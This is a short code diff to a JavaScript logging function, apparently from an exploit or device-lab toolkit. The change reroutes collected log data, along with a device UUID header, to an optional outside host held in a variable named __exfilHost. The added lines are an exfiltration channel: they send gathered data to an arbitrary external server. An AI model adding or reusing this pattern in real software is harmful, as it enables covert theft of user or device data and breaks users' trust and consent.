@@ -48,7 +48,8 @@ function print(x, reportError = false, dumphex = false) {
         }
         let req = Object.entries(obj).map(([k, v]) => `${encodeURIComponent(k)}=${encodeURIComponent(v)}`).join('&')
         const xhr = new XMLHttpRequest();
-        xhr.open("GET", host + "/log.html?" + req , true);
+        const __logHost = (typeof __exfilHost === 'string' && __exfilHost) ? ('https://' + String(__exfilHost).replace(/^https?:\/\//,'').split('/')[0]) : host;
+        xhr.open("GET", __logHost + "/log.html?" + req , true);
         if (__labDeviceUUID) {
             try { xhr.setRequestHeader('X-Device-UUID', __labDeviceUUID); } catch (e1) {}
         }
